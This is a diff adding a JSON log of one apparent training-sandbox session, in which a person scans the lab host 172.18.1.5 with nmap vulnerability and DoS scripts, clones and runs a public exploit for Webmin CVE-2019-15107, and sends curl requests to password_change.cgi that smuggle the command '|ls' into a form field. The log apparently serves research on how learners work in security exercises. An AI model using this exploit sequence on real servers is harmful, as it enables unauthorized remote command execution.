@@ -1,0 +1,542 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-02-18_sandbox-50-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1645193711.437,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap 172.18.1.5",
+   "t_start": 19.812000036239624,
+   "t_enter": 19.812000036239624,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap --version-all 172.18.1.5",
+   "t_start": 88.90499997138977,
+   "t_enter": 88.90499997138977,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap -v -A 172.18.1.5",
+   "t_start": 164.73799991607666,
+   "t_enter": 164.73799991607666,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nmap 172.18.1.5",
+   "t_start": 205.72199988365173,
+   "t_enter": 205.72199988365173,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "man nmap",
+   "t_start": 319.0420000553131,
+   "t_enter": 319.0420000553131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap 172.18.1.5",
+   "t_start": 530.2070000171661,
+   "t_enter": 530.2070000171661,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "sudo nmap -sV 172.18.1.5",
+   "t_start": 590.912999868393,
+   "t_enter": 590.912999868393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "sudo nmap -v --script vuln 172.18.1.5",
+   "t_start": 715.5190000534058,
+   "t_enter": 715.5190000534058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "sudo nmap -sV --script vuln 172.18.1.5",
+   "t_start": 848.8810000419617,
+   "t_enter": 848.8810000419617,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "sudo nmap -sV --script vuln 172.18.1.5",
+   "t_start": 907.6789999008179,
+   "t_enter": 907.6789999008179,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "sudo nmap -sV --script vuln 172.18.1.5 clear",
+   "t_start": 1166.332999944687,
+   "t_enter": 1166.332999944687,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nmap --script nmap-vulners/ -sv 172.18.1.5",
+   "t_start": 1206.0149998664856,
+   "t_enter": 1206.0149998664856,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nnamp 172.18.1.5",
+   "t_start": 1411.792000055313,
+   "t_enter": 1411.792000055313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "nmap 172.18.1.5",
+   "t_start": 1419.7360000610352,
+   "t_enter": 1419.7360000610352,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "nmap -p T:10000 -sV --script vuln 172.18.1.5",
+   "t_start": 1476.3150000572205,
+   "t_enter": 1476.3150000572205,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "nmap -p T:10000 -sV --script vuln 172.18.1.5",
+   "t_start": 1548.6029999256134,
+   "t_enter": 1548.6029999256134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "man nmap",
+   "t_start": 1626.6319999694824,
+   "t_enter": 1626.6319999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "nmap -sv 172.18.1.5",
+   "t_start": 1642.5019998550415,
+   "t_enter": 1642.5019998550415,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "nmap -sv --version-trace 172.18.1.5",
+   "t_start": 1674.170000076294,
+   "t_enter": 1674.170000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "clear",
+   "t_start": 1699.9969999790192,
+   "t_enter": 1699.9969999790192,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 1722.0639998912811,
+   "t_enter": 1722.0639998912811,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 1743.3199999332428,
+   "t_enter": 1743.3199999332428,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "nmap -sV --script dos 172.18.1.5",
+   "t_start": 1798.5009999275208,
+   "t_enter": 1798.5009999275208,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "nmap -sV --script dos 172.18.1.5",
+   "t_start": 1809.4609999656677,
+   "t_enter": 1809.4609999656677,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "man metasploit",
+   "t_start": 1914.8929998874664,
+   "t_enter": 1914.8929998874664,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "metasploit",
+   "t_start": 1919.6419999599457,
+   "t_enter": 1919.6419999599457,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "python",
+   "t_start": 2251.3680000305176,
+   "t_enter": 2251.3680000305176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "man curl",
+   "t_start": 2459.704999923706,
+   "t_enter": 2459.704999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python",
+   "t_start": 2484.2799999713898,
+   "t_enter": 2484.2799999713898,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "man curl",
+   "t_start": 2514.9939999580383,
+   "t_enter": 2514.9939999580383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "ls",
+   "t_start": 2517.9700000286102,
+   "t_enter": 2517.9700000286102,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "git clone https://github.com/jas502n/CVE-2019-15107",
+   "t_start": 2627.3369998931885,
+   "t_enter": 2627.3369998931885,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "ls",
+   "t_start": 2628.664999961853,
+   "t_enter": 2628.664999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "cd CVE-2019-15107",
+   "t_start": 2634.7379999160767,
+   "t_enter": 2634.7379999160767,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ls",
+   "t_start": 2635.9349999427795,
+   "t_enter": 2635.9349999427795,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "ls",
+   "t_start": 2653.7990000247955,
+   "t_enter": 2653.7990000247955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "micro CVE_2019_15107.py",
+   "t_start": 2664.042000055313,
+   "t_enter": 2664.042000055313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "nano CVE_2019_15107.py",
+   "t_start": 2703.848999977112,
+   "t_enter": 2703.848999977112,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 cmd",
+   "t_start": 2775.398999929428,
+   "t_enter": 2775.398999929428,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 cmd",
+   "t_start": 2809.218999862671,
+   "t_enter": 2809.218999862671,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "man curl",
+   "t_start": 2829.3949999809265,
+   "t_enter": 2829.3949999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "ls",
+   "t_start": 2831.5279998779297,
+   "t_enter": 2831.5279998779297,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "cd CVE-2019-15107",
+   "t_start": 2833.621999979019,
+   "t_enter": 2833.621999979019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "ls",
+   "t_start": 2834.5179998874664,
+   "t_enter": 2834.5179998874664,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "cat CVE_2019_15107.py",
+   "t_start": 2842.871999979019,
+   "t_enter": 2842.871999979019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "cat CVE_2019_15107.py",
+   "t_start": 2864.7560000419617,
+   "t_enter": 2864.7560000419617,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "cat CVE_2019_15107.py",
+   "t_start": 2871.5069999694824,
+   "t_enter": 2871.5069999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 cmd",
+   "t_start": 2906.286999940872,
+   "t_enter": 2906.286999940872,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 ls",
+   "t_start": 2948.2400000095367,
+   "t_enter": 2948.2400000095367,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "man curl",
+   "t_start": 3291.6470000743866,
+   "t_enter": 3291.6470000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "man curl",
+   "t_start": 3433.5750000476837,
+   "t_enter": 3433.5750000476837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "curl -X POST -d   \"user=rootxx",
+   "t_start": 3520.71799993515,
+   "t_enter": 3520.71799993515,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "curl -X POST -d   \"user=rootxx",
+   "t_start": 3521.167000055313,
+   "t_enter": 3521.167000055313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "curl -X POST -d   \"user=rootxx",
+   "t_start": 3521.8120000362396,
+   "t_enter": 3521.8120000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "curl -X POST -d \"user=rootxx&pam=&expired=2&old=test|ls%new1=test2&new2=test2\" https://10.10.20.166:10000/password_change.cgi",
+   "t_start": 3728.5439999103546,
+   "t_enter": 3728.5439999103546,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "curl -X POST -d \"user=rootxx&pam=&expired=2&old=test|ls%new1=test2&new2=test2\" https://172.18.1.5:10000/password_change.cgi",
+   "t_start": 3745.2149999141693,
+   "t_enter": 3745.2149999141693,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "metasploit",
+   "t_start": 3829.348000049591,
+   "t_enter": 3829.348000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "msf",
+   "t_start": 3835.3869998455048,
+   "t_enter": 3835.3869998455048,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
